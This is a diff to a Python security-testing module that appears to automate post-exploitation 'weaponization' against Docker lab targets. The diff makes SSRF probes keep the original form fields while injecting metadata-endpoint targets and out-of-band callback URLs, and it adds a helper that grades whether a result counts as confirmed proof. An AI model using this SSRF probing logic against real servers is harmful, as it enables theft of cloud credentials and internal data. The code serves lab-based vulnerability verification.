@@ -13,7 +13,7 @@ SECURITY: Only runs against ephemeral Docker labs created by binoracle.
 import re
 from typing import Optional, Callable
 
-__all__ = ["run_weaponization"]
+__all__ = ["run_weaponization", "weaponization_is_hard_proof", "WEAPONIZATION_WEAK_CONFIDENCE"]
 
 _TIMEOUT = 20  # seconds per weaponization HTTP request
 
@@ -1004,6 +1004,18 @@ def _weaponize_ssrf(boot, res, step_fn) -> dict:
     endpoint = ev.get("endpoint") or ev.get("ep", "")
     param = (ev.get("url_param") or ev.get("parametro_ganador") or ev.get("param") or "")
     method = ev.get("metodo") or ev.get("method") or "GET"
+    # Full original request, preserved the same way the sibling _weaponize_sqli does (and
+    # verify_generic_ssrf's own `dict(parameters)` base): every probe below must build ON TOP
+    # of this and only override the single SSRF-triggering field, never replace the whole
+    # params/data dict with just {param: ...} -- otherwise CSRF tokens/other required form
+    # fields the originally-verified exploit needed get silently dropped and the probe request
+    # never reaches the vulnerable code path at all.
+    base_params = {k: v for k, v in ev.items()
+                   if k not in ("url_param", "parametro_ganador", "param", "tecnica",
+                                "endpoint", "ep", "metodo", "method", "ssrf_header",
+                                "vuln_class") and isinstance(v, str)}
+    base_params = {k: v for k, v in base_params.items()
+                   if not k.startswith("_") and not k.startswith("canal")}
 
     _step(step_fn, f"SSRF post-exploit: probing metadata endpoints (param={param!r})")
 
@@ -1038,7 +1050,8 @@ def _weaponize_ssrf(boot, res, step_fn) -> dict:
                 import time as _ssrf_time
                 callback_token = _ssrf_secrets.token_hex(8)
                 callback_url = f"http://{listener}:8080/binoracle-ssrf-{callback_token}"
-                p = {param: callback_url}
+                p = dict(base_params)
+                p[param] = callback_url
                 _send(boot, method, endpoint,
                       params=p if method.upper() == "GET" else None,
                       data=p if method.upper() != "GET" else None)
@@ -1068,7 +1081,8 @@ def _weaponize_ssrf(boot, res, step_fn) -> dict:
 
     found = {}
     for label, target_url in probe_targets:
-        p = {param: target_url}
+        p = dict(base_params)
+        p[param] = target_url
         r = _send(boot, method, endpoint,
                   params=p if method.upper() == "GET" else None,
                   data=p if method.upper() != "GET" else None)
@@ -1670,6 +1684,37 @@ def _weaponize_info_disclosure(boot, res, step_fn) -> dict:
         "data": {"body_snippet": _body[:300], "endpoint": _ep},
         "impact": "Information disclosed — no high-value secret patterns matched",
     }
+
+
+# Weaponization results for SOME techniques (currently only _weaponize_ssrf) carry an
+# explicit `confidence` field distinguishing a hard, out-of-band-confirmed proof
+# ("confirmed_real_request") from a weaker, response-shape-only signal
+# ("metadata_shape_match_only"/"unconfirmed") -- see _weaponize_ssrf's module docstring.
+# Techniques without this field (sqli/lfi/rce/...) don't make that distinction yet; callers
+# must not penalize them for its absence, only respect it where a handler actually sets it.
+WEAPONIZATION_WEAK_CONFIDENCE = frozenset({"metadata_shape_match_only", "unconfirmed"})
+
+
+def weaponization_is_hard_proof(wep: Optional[dict]) -> bool:
+    """True when a weaponization result dict counts as HARD PROOF for escalation/gating
+    purposes (e.g. cve_agent.py's SanityGuy trigger and its weaponization-persistence gate).
+
+    General and technique-agnostic, not SSRF-specific: first applies the same
+    technique-not-in-(not_applicable/error/None/"") check every caller already used, then
+    ADDITIONALLY downgrades a result whose `confidence` field (when present) marks it as a
+    weak, response-shape-only signal rather than a real out-of-band-confirmed one. A handler
+    that never sets `confidence` (sqli/lfi/rce/...) is evaluated purely on `technique`, exactly
+    as every caller behaved before this helper existed -- so this never changes behavior for
+    non-SSRF weaponization results, only prevents a weak SSRF probe from being conflated with a
+    real confirmed callback at the two escalation gates in cve_agent.py."""
+    if not isinstance(wep, dict) or not wep:
+        return False
+    if wep.get("technique") in ("not_applicable", "error", None, ""):
+        return False
+    _confidence = wep.get("confidence")
+    if _confidence and _confidence in WEAPONIZATION_WEAK_CONFIDENCE:
+        return False
+    return True
 
 
 def run_weaponization(boot, res, step: Optional[Callable] = None) -> dict:
